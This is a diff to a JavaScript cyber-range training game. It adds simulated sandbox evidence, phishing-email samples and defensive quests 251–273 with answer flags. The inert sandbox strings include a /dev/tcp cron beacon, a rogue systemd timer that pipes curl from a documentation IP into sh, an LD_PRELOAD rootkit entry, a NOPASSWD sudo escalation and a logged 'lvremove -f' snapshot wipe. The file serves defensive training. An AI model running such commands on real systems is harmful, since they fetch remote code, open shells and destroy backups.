@@ -244,6 +244,71 @@ const VLAB_SANDBOX = {
         '*/5 * * * * shadow /bin/bash -c "exec 5<>/dev/tcp/198.51.100.77/4444; echo RlN7Q1JPTl9QRVJTSVNUXzQ0NDR9 >&5"'
       ]
     },
+    '/var/www/html/.shell.php': {
+      mode: '0644', owner: 'www-data',
+      lines: [
+        '<?php /* DEFACED PORTAL BACKDOOR SAMPLE (INERT TEXT ONLY) */',
+        '// Discovered during national portal integrity audit -> Eradicate live: rm /var/www/html/.shell.php',
+        '// BACKDOOR_IOC_TAG=FS{WEBSHELL_ERADICATED_261}',
+        '?>'
+      ]
+    },
+    '/etc/ld.so.preload': {
+      mode: '0644', owner: 'root',
+      lines: [
+        '/lib/x86_64-linux-gnu/.libhide.so   # USERLAND ROOTKIT PRELOAD! Eradicate live: rm /etc/ld.so.preload',
+        '# ROOTKIT_AUDIT_TAG=FS{LD_PRELOAD_CLEAN_263}'
+      ]
+    },
+    '/etc/sudoers.d/ops': {
+      mode: '0440', owner: 'root',
+      lines: [
+        '# CRITICAL PRIVILEGE ESCALATION RISK — www-data granted passwordless sudo!',
+        'www-data ALL=(ALL) NOPASSWD: /usr/bin/find   # Fix live: patch sudoers restrict',
+        '# AUDIT_FLAG=FS{SUDOERS_NOPASS_264}'
+      ]
+    },
+    '/var/log/nginx/ddos.log': {
+      mode: '0644', owner: 'www-data',
+      lines: [
+        '2027-01-02T23:10:01Z [EDGE-WAF] src=198.51.100.200 reqs_per_sec=18400 uri=/login status=429 vector=L7_HTTP_FLOOD tag=FS{DDOS_L7_200}',
+        '2027-01-02T23:10:02Z [KERNEL]   tcp_syn_backlog=99% syncookies=OFF -> Enable via: patch ddos syn-cookies',
+        '2027-01-02T23:10:04Z [EDGE-WAF] Recommend: ufw deny from 198.51.100.200 && patch ddos rate-zone'
+      ]
+    },
+    '/opt/app/sbom.json': {
+      mode: '0644', owner: 'analyst',
+      lines: [
+        '{ "bomFormat": "CycloneDX", "specVersion": "1.6",',
+        '  "components": [',
+        '    { "name": "xml-parse-lite", "version": "1.2.0", "cve": "CVE-2026-44102", "cvss": 9.1, "fixedIn": "1.4.2", "flag": "FS{SBOM_CVE_44102}" },',
+        '    { "name": "safe-crypto-ed", "version": "3.1.0", "cve": "NONE" }',
+        '  ] }'
+      ]
+    },
+    '/opt/cloud/cloudtrail.json': {
+      mode: '0640', owner: 'root',
+      lines: [
+        '{ "eventTime": "2027-01-02T22:41:09Z", "userIdentity": "dev-ci-bot", "sourceIPAddress": "203.0.113.177",',
+        '  "eventName": "iam:AttachUserPolicy", "policyArn": "arn:aws:iam::aws:policy/AdministratorAccess",',
+        '  "alert": "UNAUTHORIZED_IAM_ESCALATION", "auditFlag": "FS{CLOUDTRAIL_IAM_177}" }'
+      ]
+    },
+    '/var/log/canary.log': {
+      mode: '0640', owner: 'root',
+      lines: [
+        '2027-01-02T23:22:14Z [CANARY-ALERT] Decoy file "/srv/finance/Q4_payroll_decoy.xlsx" opened by src=10.10.25.91 user=svc_temp!',
+        '2027-01-02T23:22:15Z [CANARY-TAG]   ZERO_FALSE_POSITIVE_TRIPWIRE -> FS{CANARY_TRIPWIRE_91}'
+      ]
+    },
+    '/var/log/ransomware_edr.log': {
+      mode: '0600', owner: 'root',
+      lines: [
+        '2027-01-02T23:30:02Z [EDR-CRITICAL] host=pos-store-01 cmd="lvremove -f /dev/vg0/snap_backup" tactic=T1490(InhibitSystemRecovery)',
+        '2027-01-02T23:30:04Z [EDR-CRITICAL] Mass file rename burst: 420 files -> *.locked27 in 1.8s! Ransom_Tag=FS{RANSOM_T1490_STOP}',
+        '2027-01-02T23:30:05Z [DEFENSE-PLAYBOOK] Immediately run: isolate pos-store-01 && patch backup verify-offline'
+      ]
+    },
     '/etc/redis/redis.conf': {
       mode: '0640', owner: 'redis',
       lines: [
@@ -777,8 +842,48 @@ const VLAB_SANDBOX = {
     'c2-sync.fs.local': [
       `c2-sync.fs.local.          60  IN TXT   "${b64('FS{OSINT_DNS_TXT_B64}')}"`,
       'ns1.c2-sync.fs.local.      60  IN A     198.51.100.77'
+    ],
+    'gov-portal.fs.local': [
+      'gov-portal.fs.local.       300 IN A     10.10.35.60',
+      'gov-portal.fs.local.       300 IN CAA   0 issue "letsencrypt.org"  # Restricts rogue CA issuance! FLAG=FS{GOV_CAA_LOCK_269}',
+      'gov-portal.fs.local.       300 IN DS    44102 13 2 9F8A7B...       # DNSSEC Signed Zone! FLAG=FS{GOV_DNSSEC_44102}',
+      'gov-portal.fs.local.       300 IN TXT   "hsts=max-age=63072000; includeSubDomains; preload"'
     ]
   },
+  /* --- Virtual Anti-Scam & Anti-Phishing Email Forensics (`mail-inspect <file>`) --- */
+  emails: {
+    'phishing_gov.eml': [
+      '=== [ANTI-PHISHING EMAIL HEADER FORENSICS :: phishing_gov.eml] ===',
+      'From: "National Tax Refund Desk" <alerts@tax-portal-gov.fs.local>',
+      'Return-Path: <bounce@xn--gov-portl-02a.invalid>   [CRITICAL — Punycode Homograph Lookalike Domain!]',
+      'Received: from mail.scam-relay.invalid (203.0.113.211) by mx.citizen.fs.local',
+      'Authentication-Results: spf=fail (203.0.113.211 not authorized); dkim=none; dmarc=fail action=quarantine',
+      'Phishing-URL: https://xn--gov-portl-02a.invalid/claim-refund?tok=' + b64('FS{PHISH_PUNYCODE_251}'),
+      'DEFENSE: Report originating IP 203.0.113.211 + Punycode domain to CERT & run "ufw deny from 203.0.113.211"!'
+    ],
+    'scam_bank.eml': [
+      '=== [ANTI-SCAM BANKING FRAUD HEADER FORENSICS :: scam_bank.eml] ===',
+      'From: "Urgent Account Suspension" <security@my-bank-alert.invalid>',
+      'Reply-To: fraud-collector@proton-drop.invalid   [CRITICAL — Reply-To Hijack Mismatch!]',
+      'X-Originating-IP: [198.51.100.144]',
+      'Body-Excerpt: "Click within 10 minutes and enter your 6-digit SMS OTP or lose access!"',
+      'Embedded-Tracker-Hex: ' + hex('FS{SCAM_OTP_PHISH_252}'),
+      'DEFENSE: Never enter OTPs on emailed links — enable FIDO2 passkeys & sinkhole scam domain via "patch dns sinkhole"!'
+    ],
+    'bec_wire.eml': [
+      '=== [BUSINESS EMAIL COMPROMISE (BEC) AUDIT :: bec_wire.eml] ===',
+      'From: "Chief Executive Officer" <ceo@company-payro11.invalid>   [CRITICAL — Typosquatted "11" for "ll"!]',
+      'Subject: URGENT CONFIDENTIAL WIRE TRANSFER — DO NOT CALL',
+      'Authentication-Results: spf=softfail; dkim=fail; dmarc=fail',
+      'Audit-IOC: FS{BEC_TYPOSQUAT_253} | Defense: Out-of-band phone callback + "patch mail block-lookalike"'
+    ]
+  },
+  /* --- Virtual Systemd Timers & Persistence Units (`systemctl`) --- */
+  systemdTimers: [
+    { unit: 'apt-daily.timer', state: 'active', desc: 'Daily Debian security updates', rogue: false },
+    { unit: 'fstrim.timer', state: 'active', desc: 'Weekly SSD discard maintenance', rogue: false },
+    { unit: 'rogue-sync.timer', state: 'active', desc: 'ExecStart=/bin/sh -c "curl -s http://198.51.100.77/replant | sh" # FS{SYSTEMD_PERSIST_262}', rogue: true }
+  ],
   tlsCerts: {
     'lab-vault-01.fs.local': [
       'Subject : CN=lab-vault-01.fs.local, O=FuturisticSoftwares Cyber-Range',
@@ -1024,25 +1129,25 @@ const VLAB_SANDBOX = {
   }
 };
 
-/* ==================== 10-RANK CAREER LADDER (250 MISSIONS | 67,500 XP) ==================== */
+/* ==================== 10-RANK CAREER LADDER (300 MISSIONS | 82,800 XP) ==================== */
 const RANKS = [
-  { rank: 0, title: 'RANK 0 // SECURITY TRAINEE', minSolved: 0, minXp: 0, reqEasy: 0, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'PHASE 1: EASY Tier (65 hands-on tasks + Beginner Path) + 67 Crypto/Codec Tools + Virtual Linux Lab' },
-  { rank: 1, title: 'RANK 1 // TIER-1 SOC ANALYST', minSolved: 25, minXp: 2500, reqEasy: 25, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'SOC Analyst Badge + Full Sandbox Evidence Vault + Lab VPN Tunnel Ready' },
-  { rank: 2, title: 'RANK 2 // CYBER FOUNDATIONS SPECIALIST', minSolved: 65, minXp: 6500, reqEasy: 65, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'PHASE 2 UNLOCKED: NORMAL/MEDIUM Tier (75 tasks) + 12 VPN Cyber-Range VMs + 50 Bug Bounty Cases' },
-  { rank: 3, title: 'RANK 3 // NETWORK & WEB DEFENDER (MIRAGE)', minSolved: 100, minXp: 13500, reqEasy: 65, reqNormal: 35, reqHard: 0, reqElite: 0, unlock: 'SECTOR MIRAGE (V-Display, VPN/WG Lab Hub, CyberRange Lab v1.0, CyberBrowser v4.0, World Preview)' },
-  { rank: 4, title: 'RANK 4 // BLUE-TEAM SECURITY ENGINEER', minSolved: 140, minXp: 21500, reqEasy: 65, reqNormal: 75, reqHard: 0, reqElite: 0, unlock: 'PHASE 3 UNLOCKED: HARD Tier (60 tasks) + Reversing, Binary Defense, Cloud/K8s & Mobile/HW Labs' },
-  { rank: 5, title: 'RANK 5 // DFIR INCIDENT RESPONDER', minSolved: 170, minXp: 32000, reqEasy: 65, reqNormal: 75, reqHard: 30, reqElite: 0, unlock: 'DFIR Forensics, Stego & Cloud Hardening Seal' },
-  { rank: 6, title: 'RANK 6 // SENIOR THREAT HUNTER', minSolved: 200, minXp: 42500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 0, unlock: 'PHASE 4 UNLOCKED: ELITE Tier (50 Apex Boss tasks across all 9 CTF Categories)' },
-  { rank: 7, title: 'RANK 7 // ADVERSARY DEFENSE SPECIALIST', minSolved: 216, minXp: 50500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 16, unlock: 'Red/Blue Adversary Defense Seal' },
-  { rank: 8, title: 'RANK 8 // PRINCIPAL SECURITY ARCHITECT', minSolved: 233, minXp: 59000, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 33, unlock: 'Zero-Trust Enterprise Architect Seal' },
-  { rank: 9, title: 'RANK 9 // CISO GRANDMASTER WHITE-HAT', minSolved: 250, minXp: 67500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 50, unlock: 'ALL 250/250 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!' }
+  { rank: 0, title: 'RANK 0 // SECURITY TRAINEE', minSolved: 0, minXp: 0, reqEasy: 0, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'PHASE 1: EASY Tier (75 hands-on tasks incl. Anti-Scam & Beginner Path) + 67 Crypto/Codec Tools + Virtual Linux Lab' },
+  { rank: 1, title: 'RANK 1 // TIER-1 SOC ANALYST', minSolved: 30, minXp: 3000, reqEasy: 30, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'SOC Analyst Badge + Full Sandbox Evidence Vault + Lab VPN Tunnel Ready' },
+  { rank: 2, title: 'RANK 2 // CYBER FOUNDATIONS SPECIALIST', minSolved: 75, minXp: 7500, reqEasy: 75, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'PHASE 2 UNLOCKED: NORMAL/MEDIUM Tier (87 tasks) + 12 VPN Cyber-Range VMs + National Portal Defense' },
+  { rank: 3, title: 'RANK 3 // NETWORK & WEB DEFENDER (MIRAGE)', minSolved: 118, minXp: 16100, reqEasy: 75, reqNormal: 43, reqHard: 0, reqElite: 0, unlock: 'SECTOR MIRAGE (V-Display, VPN/WG Lab Hub, CyberRange Lab v1.0, CyberBrowser v4.0, World Preview)' },
+  { rank: 4, title: 'RANK 4 // BLUE-TEAM SECURITY ENGINEER', minSolved: 162, minXp: 24900, reqEasy: 75, reqNormal: 87, reqHard: 0, reqElite: 0, unlock: 'PHASE 3 UNLOCKED: HARD Tier (74 tasks) + Ransomware Defense, CloudTrail, Reversing, Binary Defense & Mobile/HW' },
+  { rank: 5, title: 'RANK 5 // DFIR INCIDENT RESPONDER', minSolved: 199, minXp: 37850, reqEasy: 75, reqNormal: 87, reqHard: 37, reqElite: 0, unlock: 'DFIR Forensics, Ransomware Containment & Cloud Hardening Seal' },
+  { rank: 6, title: 'RANK 6 // SENIOR THREAT HUNTER', minSolved: 236, minXp: 50800, reqEasy: 75, reqNormal: 87, reqHard: 74, reqElite: 0, unlock: 'PHASE 4 UNLOCKED: ELITE Tier (64 Sovereign Defense & Apex Boss tasks across all 9 Categories)' },
+  { rank: 7, title: 'RANK 7 // ADVERSARY DEFENSE SPECIALIST', minSolved: 257, minXp: 61300, reqEasy: 75, reqNormal: 87, reqHard: 74, reqElite: 21, unlock: 'National Cyber-Defense & Adversary Containment Seal' },
+  { rank: 8, title: 'RANK 8 // PRINCIPAL SECURITY ARCHITECT', minSolved: 279, minXp: 72300, reqEasy: 75, reqNormal: 87, reqHard: 74, reqElite: 43, unlock: 'Zero-Trust Sovereign Infrastructure Architect Seal' },
+  { rank: 9, title: 'RANK 9 // CISO GRANDMASTER WHITE-HAT', minSolved: 300, minXp: 82800, reqEasy: 75, reqNormal: 87, reqHard: 74, reqElite: 64, unlock: 'ALL 300/300 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!' }
 ];
 
 const TIER_META = {
-  easy:   { label: 'EASY',   xp: 100, reqRank: 0, range: '65 Tasks' },
-  normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '75 Tasks' },
-  hard:   { label: 'HARD',   xp: 350, reqRank: 4, range: '60 Tasks' },
-  elite:  { label: 'ELITE',  xp: 500, reqRank: 6, range: '50 Tasks' }
+  easy:   { label: 'EASY',   xp: 100, reqRank: 0, range: '75 Tasks' },
+  normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '87 Tasks' },
+  hard:   { label: 'HARD',   xp: 350, reqRank: 4, range: '74 Tasks' },
+  elite:  { label: 'ELITE',  xp: 500, reqRank: 6, range: '64 Tasks' }
 };
 
 const FEEL_BY_TIER = {
@@ -2862,7 +2967,362 @@ const QUESTS = [
     `[🏆 FINAL BOSS 250/250] Synthesize your mastery across ALL 9 CTF Categories (Web, Crypto, Forensics, OSINT, Reversing, Pwn Defense, Stego, Misc, Mobile & Hardware)! Unwrap this final 4-layer Sovereign Seal: "${b64(xorKeyHex(rev(atbash('FS{CISO_GRANDMASTER_250}')), 'APEX'))}" (b64dec -> xor APEX -> rev -> atbash) to unlock FULL UNRESTRICTED WORLD CYBER-INTEL & TIER-1 WALL OF FAME!`,
     ['fs{ciso_grandmaster_250}', 'ciso_grandmaster_250'],
     'Chain: b64dec <seal> -> xor APEX <out> -> rev <out> -> atbash <out> -> flag FS{CISO_GRANDMASTER_250}', 'b64dec',
-    'CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 250/250 Un-Googleable Hands-On CTF Missions across all 9 cybersecurity disciplines (67,500 XP) — FULL UNRESTRICTED WORLD ACCESS & OFFICIAL WALL OF FAME ARE UNLOCKED!',
+    'CONGRATULATIONS! You mastered all 250 core missions — now advance into Missions 251–300 (Citizen Anti-Scam, National Infrastructure & Sovereign Cyber Defense)!',
+    { category: 'Crypto', difficultyFeel: 'Apex Boss' }),
+
+  /* ==================== +50 ETHICAL REAL-WORLD CITIZEN, ENTERPRISE & NATIONAL CYBER-DEFENSE MISSIONS (251 - 300) ==================== */
+  /* --- 10 NEW EASY MISSIONS (251 - 260): Anti-Scam, Anti-Phishing & Citizen Protection --- */
+  makeQuest(251, 'easy', 'Anti-Scam & Email DFIR', 'Citizen Shield #01: Spoofed Gov Tax Phishing Punycode Audit',
+    '[ANTI-SCAM LAB] A scam ring emailed citizens claiming a fake tax refund! Run "mail-inspect phishing_gov.eml", spot the Punycode lookalike Return-Path (xn--...), and Base64-decode the ?tok= payload via "b64dec"!',
+    ['fs{phish_punycode_251}'],
+    'Chain: mail-inspect phishing_gov.eml -> b64dec <tok_value>', 'mail-inspect',
+    'Inspecting Return-Path, Authentication-Results (SPF/DKIM/DMARC), and xn-- Punycode domains protects citizens from fake government portals.',
+    { category: 'Forensics' }),
+
+  makeQuest(252, 'easy', 'Anti-Scam & Email DFIR', 'Citizen Shield #02: Fake Bank OTP Scam Tracker Extraction',
+    '[ANTI-SCAM LAB] Run "mail-inspect scam_bank.eml" to expose a Reply-To hijack attempting to steal citizens\' 6-digit SMS OTPs — decode Embedded-Tracker-Hex via "hex2txt"!',
+    ['fs{scam_otp_phish_252}'],
+    'Chain: mail-inspect scam_bank.eml -> hex2txt <hex>', 'mail-inspect',
+    'Real banks never demand 6-digit OTP codes via urgent email links; stripping tracker IOCs helps CERT shut down scam relays fast.',
+    { category: 'Forensics' }),
+
+  makeQuest(253, 'easy', 'Anti-Scam & Email DFIR', 'Citizen Shield #03: CEO Typosquatting BEC Header Hunt',
+    '[ANTI-SCAM LAB] Inspect "mail-inspect bec_wire.eml" — scammers swapped "ll" for "11" in the sender domain to trick finance staff! Extract the Audit-IOC FS{...} flag!',
+    ['fs{bec_typosquat_253}'],
+    'Run: mail-inspect bec_wire.eml and read the Audit-IOC line.', 'mail-inspect',
+    'Typosquatted domains ("payro11") plus urgency pressure ("DO NOT CALL") are textbook Business Email Compromise indicators.',
+    { category: 'Forensics' }),
+
+  makeQuest(254, 'easy', 'Anti-Scam Defense', 'Citizen Shield #04: Live Phishing Relay IP Firewall Block',
+    '[⚡ LIVE ACTION] From "mail-inspect phishing_gov.eml", identify the scam relay IP (203.0.113.211) that failed SPF and BLOCK it LIVE on the perimeter gateway via "ufw deny from 203.0.113.211"!',
+    ['fs{blocked_phish_211}'],
+    'Step 1: mail-inspect phishing_gov.eml  |  Step 2: ufw deny from 203.0.113.211', 'ufw',
+    'Blocking verified phishing relay IPs immediately halts bulk scam waves targeting employees and citizens.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)203\\.0\\.113\\.211\\b'], actionExample: 'ufw deny from 203.0.113.211' }),
+
+  makeQuest(255, 'easy', 'Anti-Scam Defense', 'Citizen Shield #05: Live Scam Domain DNS Sinkhole',
+    '[⚡ LIVE ACTION] Protect every workstation on the local network from accidentally visiting fake banking/gov scam domains by enabling protective DNS sinkholing LIVE via "patch dns sinkhole"!',
+    ['fs{patch_dns_sinkhole}'],
+    'Execute live command: patch dns sinkhole', 'patch',
+    'Protective DNS sinkholes redirect known scam and malware domains to a safe warning page before any credential is entered.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+dns\\s+sinkhole$'], actionExample: 'patch dns sinkhole' }),
+
+  makeQuest(256, 'easy', 'Anti-Scam Defense', 'Citizen Shield #06: Live Lookalike & Punycode Mail Filter',
+    '[⚡ LIVE ACTION] Block incoming typosquatted and xn-- Punycode homograph domains at the mail gateway LIVE via "patch mail block-lookalike"!',
+    ['fs{patch_mail_lookalike}'],
+    'Execute live command: patch mail block-lookalike', 'patch',
+    'Quarantining newly registered lookalike and Punycode lookalike domains neutralizes impersonation scams before they reach inboxes.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+mail\\s+block-lookalike$'], actionExample: 'patch mail block-lookalike' }),
+
+  makeQuest(257, 'easy', 'Anti-Scam & OSINT', 'Citizen Shield #07: Scam Infrastructure IOC Extraction',
+    '[OSINT/DFIR LAB] Run built-in "iocs Scam alert from 198.51.100.144 via https://fake-aid.invalid contact fraud@scam.invalid CVE-2026-9901" to test offline IOC extraction — submit the extracted IPv4!',
+    ['198.51.100.144'],
+    'Run: iocs Scam alert from 198.51.100.144 ... and read IPv4.', 'iocs',
+    'Extracting structured IOCs (IPs, URLs, emails, hashes) lets defenders file clean takedown tickets with registrars and CERTs.',
+    { category: 'OSINT' }),
+
+  makeQuest(258, 'easy', 'Anti-Scam & Crypto', 'Citizen Shield #08: Fake Support Wallet Seed Audit Education',
+    `[CRYPTO LAB] Scammers lure victims into pasting 12-word recovery phrases on phishing sites! Decode this offline citizen-safety warning (Base64): "${b64('FS{NEVER_SHARE_SEED_258}')}" via "b64dec"!`,
+    ['fs{never_share_seed_258}'],
+    'Run: b64dec <string>', 'b64dec',
+    'No legitimate developer, bank, or government agency will EVER ask for your 12/24-word seed phrase or OTP code.',
+    { category: 'Crypto' }),
+
+  makeQuest(259, 'easy', 'Anti-Scam Defense', 'Citizen Shield #09: Lawful CERT Scam Report Hash Seal',
+    '[DFIR LAB] Prepare tamper-proof evidence for police/CERT takedown: hash the evidence string "cert-phish-203.0.113.211" with "hash cert-phish-203.0.113.211" and submit the first 10 hex chars!',
+    ['__HASH_Q259__'],
+    'Run: hash cert-phish-203.0.113.211 -> first 10 hex chars of SHA-256.', 'hash',
+    'Attaching SHA-256 digests and UTC timestamps preserves legal chain-of-custody when reporting cybercrime to authorities.',
+    { category: 'Forensics' }),
+
+  makeQuest(260, 'easy', 'Anti-Scam Defense', 'Citizen Shield #10: Live Citizen Browser Phishing Guard',
+    '[⚡ LIVE ACTION] Enforce strict browser Safe-Browsing & DNS-over-HTTPS anti-scam filtering across managed endpoints LIVE via "patch browser safe-guard"!',
+    ['fs{patch_browser_guard}'],
+    'Execute live command: patch browser safe-guard', 'patch',
+    'Hardened browser policies block malicious redirects, drive-by downloads, and fake login popups for everyday users.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+browser\\s+safe-guard$'], actionExample: 'patch browser safe-guard' }),
+
+  /* --- 12 NEW NORMAL/MEDIUM MISSIONS (261 - 272): National Infrastructure, Portal Defacement & Linux Persistence Defense --- */
+  makeQuest(261, 'normal', 'Portal Defacement DFIR', 'Infra Shield #01: Live Webshell Backdoor Eradication',
+    '[⚡ LIVE ACTION] A defacement actor planted a hidden webshell at "/var/www/html/.shell.php"! Inspect it via "cat /var/www/html/.shell.php" then eradicate it LIVE using "rm /var/www/html/.shell.php"!',
+    ['fs{webshell_eradicated_261}'],
+    'Step 1: cat /var/www/html/.shell.php  |  Step 2: rm /var/www/html/.shell.php', 'rm',
+    'Finding hidden dotfile webshells (.shell.php) and closing the upload flaw stops repeated public portal defacements.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^rm\\s+(-[rf]+\\s+)?/var/www/html/\\.shell\\.php$'], actionExample: 'rm /var/www/html/.shell.php' }),
+
+  makeQuest(262, 'normal', 'Linux Persistence DFIR', 'Infra Shield #02: Live Rogue Systemd Timer Eradication',
+    '[⚡ LIVE ACTION] Run "systemctl list-timers" to spot a rogue persistence timer ("rogue-sync.timer") silently replanting malware! Disable it LIVE via "systemctl disable rogue-sync.timer"!',
+    ['fs{systemd_persist_262}'],
+    'Step 1: systemctl list-timers  |  Step 2: systemctl disable rogue-sync.timer', 'systemctl',
+    'Auditing systemd timers alongside cron jobs is essential on modern Linux servers because attackers hide persistence in /etc/systemd/system.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^systemctl\\s+(disable|stop|mask)(\\s+--now)?\\s+rogue-sync\\.timer$'], actionExample: 'systemctl disable rogue-sync.timer' }),
+
+  makeQuest(263, 'normal', 'Linux Rootkit Defense', 'Infra Shield #03: Live LD_PRELOAD Userland Rootkit Removal',
+    '[⚡ LIVE ACTION] Inspect "/etc/ld.so.preload" via "cat /etc/ld.so.preload" — a stealth userland rootkit (.libhide.so) hooks every process! Eradicate it LIVE via "rm /etc/ld.so.preload"!',
+    ['fs{ld_preload_clean_263}'],
+    'Step 1: cat /etc/ld.so.preload  |  Step 2: rm /etc/ld.so.preload', 'rm',
+    'Inspecting /etc/ld.so.preload catches userland rootkits that hide rogue processes and files from standard tools.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^rm\\s+(-[rf]+\\s+)?/etc/ld\\.so\\.preload$'], actionExample: 'rm /etc/ld.so.preload' }),
+
+  makeQuest(264, 'normal', 'Linux Privilege Defense', 'Infra Shield #04: Live Sudoers NOPASSWD Escalation Lock',
+    '[⚡ LIVE ACTION] Inspect "/etc/sudoers.d/ops" via "cat /etc/sudoers.d/ops" — www-data has passwordless sudo on /usr/bin/find (instant root escalation)! Seal sudoers LIVE via "patch sudoers restrict"!',
+    ['fs{sudoers_nopass_264}', 'fs{patch_sudoers}'],
+    'Step 1: cat /etc/sudoers.d/ops  |  Step 2: patch sudoers restrict', 'patch',
+    'Never grant web service accounts (www-data) NOPASSWD sudo rights on binaries like find, vim, python, or tar.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+sudoers\\s+restrict$'], actionExample: 'patch sudoers restrict' }),
+
+  makeQuest(265, 'normal', 'DDoS & Availability Defense', 'Infra Shield #05: Layer-7 HTTP Flood Log Triage',
+    '[FORENSICS LAB] Inspect "/var/log/nginx/ddos.log" via "cat /var/log/nginx/ddos.log" — spot the 18,400 req/s flood hitting /login and capture its FS{...} tag!',
+    ['fs{ddos_l7_200}'],
+    'Run: cat /var/log/nginx/ddos.log', 'cat',
+    'Correlating HTTP 429 spikes and source subnets rapidly separates real Layer-7 DDoS floods from normal traffic surges.',
+    { category: 'Forensics' }),
+
+  makeQuest(266, 'normal', 'DDoS & Availability Defense', 'Infra Shield #06: Live Layer-7 Flood Source Block',
+    '[⚡ LIVE ACTION] Block the active Layer-7 DDoS source IP discovered in "/var/log/nginx/ddos.log" (198.51.100.200) LIVE via "ufw deny from 198.51.100.200"!',
+    ['fs{blocked_ddos_200}'],
+    'Step 1: cat /var/log/nginx/ddos.log  |  Step 2: ufw deny from 198.51.100.200', 'ufw',
+    'Dropping abusive flood sources at the edge firewall protects origin CPU and database connection pools.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)198\\.51\\.100\\.200\\b'], actionExample: 'ufw deny from 198.51.100.200' }),
+
+  makeQuest(267, 'normal', 'DDoS & Availability Defense', 'Infra Shield #07: Live Kernel TCP SYN-Cookies Activation',
+    '[⚡ LIVE ACTION] "/var/log/nginx/ddos.log" flagged tcp_syn_backlog at 99% with syncookies OFF! Enable kernel SYN-flood protection LIVE via "patch ddos syn-cookies"!',
+    ['fs{patch_ddos_syncookies}'],
+    'Execute live command: patch ddos syn-cookies', 'patch',
+    'net.ipv4.tcp_syncookies=1 keeps public servers responsive during heavy TCP SYN floods without exhausting backlog queues.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+ddos\\s+syn-cookies$'], actionExample: 'patch ddos syn-cookies' }),
+
+  makeQuest(268, 'normal', 'Web Integrity Defense', 'Infra Shield #08: Live File Integrity Monitoring (FIM) Lock',
+    '[⚡ LIVE ACTION] Protect public webroot files against silent defacement by enabling real-time File Integrity Monitoring (Wazuh/AIDE) LIVE via "patch integrity fim-lock"!',
+    ['fs{patch_fim_lock}'],
+    'Execute live command: patch integrity fim-lock', 'patch',
+    'Real-time FIM alerts defenders within seconds if any unauthorized file is dropped or altered inside /var/www/html.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+integrity\\s+fim-lock$'], actionExample: 'patch integrity fim-lock' }),
+
+  makeQuest(269, 'normal', 'DNS & PKI Defense', 'Infra Shield #09: Sovereign Portal DNS CAA Certificate Lock',
+    '[OSINT/DNS LAB] Query "dig gov-portal.fs.local" to inspect its CAA (Certification Authority Authorization) record restricting which CA can issue TLS certificates, and submit its FS{...} flag!',
+    ['fs{gov_caa_lock_269}'],
+    'Run: dig gov-portal.fs.local and read the CAA record.', 'dig',
+    'DNS CAA records stop rogue or compromised certificate authorities from minting unauthorized TLS certs for your domain.',
+    { category: 'OSINT' }),
+
+  makeQuest(270, 'normal', 'DNS & PKI Defense', 'Infra Shield #10: Live DNS CAA Enforcement Patch',
+    '[⚡ LIVE ACTION] Lock certificate issuance strictly to authorized CAs across all public domains LIVE via "patch dns caa-lock"!',
+    ['fs{patch_dns_caa}'],
+    'Execute live command: patch dns caa-lock', 'patch',
+    'Pairing DNS CAA with Certificate Transparency monitoring catches misissued certificates immediately.',
+    { category: 'OSINT', missionType: 'live-action', actionPatterns: ['^patch\\s+dns\\s+caa-lock$'], actionExample: 'patch dns caa-lock' }),
+
+  makeQuest(271, 'normal', 'DDoS & Availability Defense', 'Infra Shield #11: Live Edge Rate-Limit & Challenge Zone',
+    '[⚡ LIVE ACTION] Enable adaptive Layer-7 request rate zones on /login and API endpoints LIVE via "patch ddos rate-zone"!',
+    ['fs{patch_ddos_ratezone}'],
+    'Execute live command: patch ddos rate-zone', 'patch',
+    'Layered rate limiting absorbs automated floods at the reverse proxy while keeping legitimate citizens online.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+ddos\\s+rate-zone$'], actionExample: 'patch ddos rate-zone' }),
+
+  makeQuest(272, 'normal', 'Web & Crypto Defense', 'Infra Shield #12: Defacement Alert Double-Layer IOC Decode',
+    `[CRYPTO LAB] Integrity sensor emitted an alert tag wrapped in Base32 -> Hex: "${b32(hex('FS{PORTAL_SAFE_272}'))}". Chain "b32dec" -> "hex2txt" offline!`,
+    ['fs{portal_safe_272}'],
+    'Chain: b32dec <blob> -> hex2txt <out> (or autodecode <blob>)', 'autodecode',
+    'Offline alert decoding keeps emergency incident indicators confidential during active portal defense.',
+    { category: 'Crypto' }),
+
+  /* --- 14 NEW HARD MISSIONS (273 - 286): Enterprise SOC, Ransomware Pre-Impact, SBOM CVEs, CloudTrail & Canary Tokens --- */
+  makeQuest(273, 'hard', 'Ransomware DFIR', 'SOC Defense #01: Pre-Ransomware Snapshot Wiper Detection',
+    '[FORENSICS LAB] Inspect "/var/log/ransomware_edr.log" via "cat /var/log/ransomware_edr.log" — spot the T1490 recovery-inhibition attack ("lvremove -f") and capture its Ransom_Tag!',
+    ['fs{ransom_t1490_stop}'],
